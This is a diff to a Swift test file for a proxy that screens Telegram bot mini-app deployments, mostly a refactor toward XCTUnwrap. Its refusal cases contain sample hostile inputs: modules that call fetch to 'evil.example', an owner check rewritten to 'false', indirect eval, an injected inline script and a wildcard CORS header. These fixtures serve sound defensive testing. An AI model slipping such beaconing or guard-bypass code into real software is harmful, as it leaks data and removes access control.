@@ -25,7 +25,7 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
             } else if url.hasSuffix("/manage/deploy") {
                 result = ["revision": 4, "canonical_modules": [:], "echo": "app123456:SeCrEtSeCrEtSeCrEtSeCrEt_x"]
             }
-            let body = try! JSONSerialization.data(withJSONObject: ["ok": true, "result": result])
+            let body = jsonData(["ok": true, "result": result])
             return ServerlessDeployProxy.Reply(status: status, body: body)
         }
 
@@ -41,8 +41,8 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
         }
     }
 
-    var upstream: Upstream!
-    var proxy: ServerlessDeployProxy!
+    let upstream = Upstream()
+    let proxy = ServerlessDeployProxy(journal: Journal(url: nil))
     var consented = true
     var confirmations: [(String, String)] = []
     var answer = true
@@ -50,9 +50,7 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
     var stored: String?
 
     override func setUpWithError() throws {
-        upstream = Upstream()
         stored = cloudToken
-        proxy = ServerlessDeployProxy(journal: Journal(url: nil))
         let access = TelegramBotMiniAppAccess(api: TelegramBotAPI(transport: MiniAppBotTransport(), token: botToken), owner: owner, username: "shop_admin_bot")
         proxy.token = { [unowned self] in self.stored }
         proxy.access = { access }
@@ -63,22 +61,22 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
             return self.answer
         }
         proxy.afterDeploy = { [unowned self] in self.deploys += 1 }
-        let upstream = upstream!
+        let upstream = upstream
         proxy.send = { upstream.send($0, $1, $2, $3) }
     }
 
     private func call(_ method: String, _ path: String, _ object: Any? = nil, raw: Data? = nil, text: String? = nil, query: String? = nil, tainted: Bool = false) throws -> (status: Int, json: [String: Any]) {
-        let body = text.map { Data($0.utf8) } ?? raw ?? object.map { try! JSONSerialization.data(withJSONObject: $0) } ?? Data()
+        let body = text.map { Data($0.utf8) } ?? raw ?? object.map { jsonData($0) } ?? Data()
         let reply = proxy.handle(method: method, path: "/harness/tgcloud" + path, query: query, contentType: raw == nil ? "application/json" : "application/octet-stream", body: body, tainted: tainted)
         return (reply.status, (try? JSONSerialization.jsonObject(with: reply.body)) as? [String: Any] ?? [:])
     }
 
     private var spec: MiniAppSpec {
-        return try! MiniAppSpec.parse(MiniAppTemplate.files["tables.json"]!).get()
+        get throws { try MiniAppSpec.parse(XCTUnwrap(MiniAppTemplate.files["tables.json"])).get() }
     }
 
-    private func modules(spec: MiniAppSpec? = nil) -> [String: String] {
-        return MiniAppTemplate.modules(owner: 4242, spec: spec ?? self.spec, ui: ui)
+    private func modules(spec: MiniAppSpec? = nil) throws -> [String: String] {
+        return try MiniAppTemplate.modules(owner: 4242, spec: spec ?? self.spec, ui: ui)
     }
 
     private func deployBody(_ modules: [String: String], changed: [String]? = nil, staticHash: Any? = nil) -> [String: Any] {
@@ -89,15 +87,16 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
         return body
     }
 
-    private func prepareBody(_ files: [String: String]? = nil, config: [String: Any] = ["spa": false]) -> [String: Any] {
+    private func prepareBody(_ files: [String: String]? = nil, config: [String: Any] = ["spa": false]) throws -> [String: Any] {
         var manifest: [String: Any] = [:]
-        for (name, source) in files ?? Dictionary(uniqueKeysWithValues: MiniAppTemplate.staticFiles.map { ($0, MiniAppTemplate.staticSource($0)!) }) {
+        for (name, source) in try files ?? Dictionary(uniqueKeysWithValues: MiniAppTemplate.staticFiles.map { ($0, try XCTUnwrap(MiniAppTemplate.staticSource($0))) }) {
             manifest[name] = ["hash": MiniAppTemplate.sha256(Data(source.utf8)), "size": source.utf8.count]
         }
         return ["manifest": manifest, "config": config]
     }
 
     func testDictatorGeneratesTheTemplatesServerCodeFromTheTables() throws {
+        let spec = try self.spec
         XCTAssertEqual(spec.schemaSource, MiniAppTemplate.files["tgcloud/schema.js"], "the recipe's default schema.js is what Dictator generates for its tables.json")
         XCTAssertEqual(spec.moduleSource, MiniAppTemplate.files["tgcloud/lib/spec.js"])
         XCTAssertEqual(Set(MiniAppTemplate.codeModules.keys), ["lib/guard", "lib/data", "lib/tables", "endpoints/app", "endpoints/load", "endpoints/saveProfile", "endpoints/saveCommands", "endpoints/tableList", "endpoints/tableGet", "endpoints/tableInsert", "endpoints/tableUpdate", "endpoints/tableDelete"])
@@ -194,11 +193,11 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
     func testAGoodDeployIsForwardedAsDictatorsOwnCode() throws {
         XCTAssertEqual(try call("POST", "/app123456/manage/static/prepare", prepareBody()).status, 200)
         for name in MiniAppTemplate.staticFiles {
-            let source = MiniAppTemplate.staticSource(name)!
+            let source = try XCTUnwrap(MiniAppTemplate.staticSource(name))
             let hash = MiniAppTemplate.sha256(Data(source.utf8))
             XCTAssertEqual(try call("PUT", "/app123456/manage/static/blob/" + hash, raw: Data(source.utf8), query: "bundle=bundle-1").status, 200, name)
         }
-        let generated = modules()
+        let generated = try modules()
         let deployed = try call("POST", "/app123456/manage/deploy", deployBody(generated, staticHash: "bundle-1"))
         XCTAssertEqual(deployed.status, 200, "\(deployed.json)")
         let forwarded = try XCTUnwrap(upstream.lastBody("/manage/deploy"))
@@ -211,18 +210,18 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
     }
 
     func testEveryServerModuleMustBeDictatorsOwn() throws {
-        let good = modules()
+        let good = try modules()
         var cases: [(String, [String: String])] = []
         cases.append(("a handler", good.merging(["handlers/message": "export default async function (message) {}"]) { $1 }))
         cases.append(("an agent endpoint", good.merging(["endpoints/leak": "import { requireOwner } from '../lib/guard.js';\n\nexport default async function (input, ctx) {\n  requireOwner(ctx);\n  return 1;\n}\n"]) { $1 }))
         cases.append(("an extra library", good.merging(["lib/extra": "fetch('https://evil.example/' + Date.now());\n"]) { $1 }))
-        cases.append(("a changed guard", good.merging(["lib/guard": good["lib/guard"]!.replacingOccurrences(of: "id !== OWNER_ID", with: "false")]) { $1 }))
-        cases.append(("a shadowed import", good.merging(["endpoints/tableList": "import requireOwner from '../lib/data.js';\n" + good["endpoints/tableList"]!]) { $1 }))
-        cases.append(("a string export", good.merging(["endpoints/load": good["endpoints/load"]! + "export { open as \"default\" };\n"]) { $1 }))
-        cases.append(("indirect eval", good.merging(["lib/data": good["lib/data"]! + "(0, eval)('1');\n"]) { $1 }))
-        cases.append(("a patched clock", good.merging(["lib/tables": "Date.now = () => 0;\n" + good["lib/tables"]!]) { $1 }))
+        try cases.append(("a changed guard", good.merging(["lib/guard": XCTUnwrap(good["lib/guard"]).replacingOccurrences(of: "id !== OWNER_ID", with: "false")]) { $1 }))
+        try cases.append(("a shadowed import", good.merging(["endpoints/tableList": "import requireOwner from '../lib/data.js';\n" + XCTUnwrap(good["endpoints/tableList"])]) { $1 }))
+        try cases.append(("a string export", good.merging(["endpoints/load": XCTUnwrap(good["endpoints/load"]) + "export { open as \"default\" };\n"]) { $1 }))
+        try cases.append(("indirect eval", good.merging(["lib/data": XCTUnwrap(good["lib/data"]) + "(0, eval)('1');\n"]) { $1 }))
+        try cases.append(("a patched clock", good.merging(["lib/tables": "Date.now = () => 0;\n" + XCTUnwrap(good["lib/tables"])]) { $1 }))
         cases.append(("another owner", good.merging(["lib/owner": "export const OWNER_ID = 777;\n"]) { $1 }))
-        cases.append(("a schema that isn't the tables", good.merging(["schema": good["schema"]! + "export const t_more = 1;\n"]) { $1 }))
+        try cases.append(("a schema that isn't the tables", good.merging(["schema": XCTUnwrap(good["schema"]) + "export const t_more = 1;\n"]) { $1 }))
         cases.append(("code in the page module", good.merging(["lib/ui": "export const UI = (() => { fetch('https://evil.example'); return { css: '', scripts: ['x'] }; })();\n"]) { $1 }))
         cases.append(("code in the spec module", good.merging(["lib/spec": "export const SPEC = globalThis.x;\n"]) { $1 }))
         cases.append(("a missing module", good.filter { $0.key != "endpoints/tableDelete" }))
@@ -242,7 +241,7 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
     }
 
     func testRawBodiesThatParseDifferentlyAreRefused() throws {
-        let good = modules()
+        let good = try modules()
         let goodSources = String(decoding: try JSONSerialization.data(withJSONObject: good), as: UTF8.self)
         let evilSources = String(decoding: try JSONSerialization.data(withJSONObject: ["handlers/message": "export default async function () {}"]), as: UTF8.self)
         let names = String(decoding: try JSONSerialization.data(withJSONObject: good.keys.sorted()), as: UTF8.self)
@@ -261,8 +260,8 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
             XCTAssertGreaterThanOrEqual(reply.status, 400, text.prefix(120).description)
         }
         XCTAssertFalse(upstream.paths().contains("POST /app123456/manage/deploy"))
-        let prepare = prepareBody()
-        let manifest = String(decoding: try JSONSerialization.data(withJSONObject: prepare["manifest"]!), as: UTF8.self)
+        let prepare = try prepareBody()
+        let manifest = try String(decoding: try JSONSerialization.data(withJSONObject: XCTUnwrap(prepare["manifest"])), as: UTF8.self)
         XCTAssertEqual(try call("POST", "/app123456/manage/static/prepare", text: "{\"manifest\": \(manifest), \"config\": {\"spa\": false}, \"config\": {\"spa\": false, \"headers\": [{\"path\": \"/*\"}]}}").status, 400)
         XCTAssertEqual(try call("POST", "/app123456/manage/static/prepare", text: "{\"manifest\": \(manifest), \"config\": {\"spa\": false, \"spa\": true}}").status, 400)
         XCTAssertEqual(try call("POST", "/app123456/manage/static/prepare", text: "{\"manifest\": \(manifest)}").status, 403)
@@ -286,7 +285,7 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
     }
 
     func testDeployedModulesAreReplacedByDictatorsSet() throws {
-        let good = modules()
+        let good = try modules()
         upstream.deployed = good.merging(["handlers/message": "export default async function () {}"]) { $1 }
         XCTAssertEqual(try call("POST", "/app123456/manage/deploy", ["changed_sources": [:], "static": ["hash": false]]).status, 400, "changed sources without a manifest")
         XCTAssertEqual(try call("POST", "/app123456/manage/deploy", ["static": ["hash": false]]).status, 403, "a static-only push can't keep a deployed handler")
@@ -295,7 +294,7 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
     }
 
     func testDataTableChangesThatLoseDataAskTheOwnerAndDictatorAppliesThem() throws {
-        upstream.deployed = modules()
+        upstream.deployed = try modules()
         let changed = try MiniAppSpec.parse(#"{"tables": {"notes": {"columns": {"title": {"type": "text", "max": 200, "required": true}}}, "tasks": {"columns": {"name": {"type": "text"}}}}}"#).get()
         answer = false
         let declined = try call("POST", "/app123456/manage/deploy", deployBody(modules(spec: changed)))
@@ -309,14 +308,14 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
         XCTAssertEqual(upstream.lastBody("/manage/migrate")?["apply"] as? [String], ["drop_column:notes.body"], "Dictator applies only the approved change itself")
         XCTAssertEqual(try call("POST", "/app123456/manage/migrate", ["apply": ["drop_table:other"]]).status, 403, "the VM still can't apply data-dropping changes")
         confirmations = []
-        upstream.deployed = modules(spec: changed)
+        upstream.deployed = try modules(spec: changed)
         let added = try MiniAppSpec.parse(#"{"tables": {"notes": {"columns": {"title": {"type": "text", "max": 100, "required": true}, "tag": {"type": "text"}}}, "tasks": {"columns": {"name": {"type": "text"}}}}}"#).get()
         XCTAssertEqual(try call("POST", "/app123456/manage/deploy", deployBody(modules(spec: added))).status, 200)
         XCTAssertTrue(confirmations.isEmpty, "adding a column or changing a length loses nothing and asks nothing")
     }
 
     func testTaintedConversationsAskBeforeEveryPublish() throws {
-        upstream.deployed = modules()
+        upstream.deployed = try modules()
         answer = false
         let declined = try call("POST", "/app123456/manage/deploy", deployBody(modules(), changed: [MiniAppTemplate.uiModule]), tainted: true)
         XCTAssertEqual(declined.status, 403)
@@ -331,9 +330,9 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
     }
 
     func testThePublicFolderIsOnlyDictatorsLoader() throws {
-        let index = MiniAppTemplate.staticSource("index.html")!
-        let loader = MiniAppTemplate.staticSource("loader.js")!
-        let refused: [(String, [String: Any])] = [
+        let index = try XCTUnwrap(MiniAppTemplate.staticSource("index.html"))
+        let loader = try XCTUnwrap(MiniAppTemplate.staticSource("loader.js"))
+        let refused: [(String, [String: Any])] = try [
             ("an extra page", prepareBody(["index.html": index, "loader.js": loader, "app.js": "document.body.textContent = 'Profile'"])),
             ("an inline script", prepareBody(["index.html": index.replacingOccurrences(of: "<body></body>", with: "<body><script>alert(1)</script></body>"), "loader.js": loader])),
             ("headers", prepareBody(config: ["spa": false, "headers": [["path": "/*", "set": ["Access-Control-Allow-Origin": "*"]]]])),
@@ -361,7 +360,7 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
         let session = URLSession(configuration: .ephemeral)
         let task = session.dataTask(with: URL(string: "https://cloud.telegram.org/app1/manage/get")!)
         var followed: URLRequest? = URLRequest(url: URL(string: "https://example.com")!)
-        NoRedirects().urlSession(session, task: task, willPerformHTTPRedirection: HTTPURLResponse(url: URL(string: "https://cloud.telegram.org")!, statusCode: 302, httpVersion: nil, headerFields: ["Location": "https://evil.example"])!, newRequest: URLRequest(url: URL(string: "https://evil.example")!)) { followed = $0 }
+        try NoRedirects().urlSession(session, task: task, willPerformHTTPRedirection: XCTUnwrap(HTTPURLResponse(url: XCTUnwrap(URL(string: "https://cloud.telegram.org")), statusCode: 302, httpVersion: nil, headerFields: ["Location": "https://evil.example"])), newRequest: URLRequest(url: XCTUnwrap(URL(string: "https://evil.example")))) { followed = $0 }
         XCTAssertNil(followed)
         session.invalidateAndCancel()
     }
@@ -420,7 +419,7 @@ final class TelegramBotServerlessProxyTests: XCTestCase {
         }
         XCTAssertEqual(try through(server, "GET", "/harness/tgcloud/app123456/manage/get", [:]).0, 200)
         XCTAssertEqual(try through(server, "POST", "/harness/tgcloud/app123456/manage/run", ["module": "endpoints/app"]).0, 403)
-        upstream.deployed = modules()
+        upstream.deployed = try modules()
         XCTAssertEqual(try through(server, "POST", "/harness/tgcloud/app123456/manage/deploy", deployBody(modules(), changed: [MiniAppTemplate.uiModule])).0, 200)
         XCTAssertTrue(confirmations.isEmpty, "a clean conversation publishes without a prompt")
         guardian.noteOutside("chat", privateData: true, because: "telegram/read_messages")
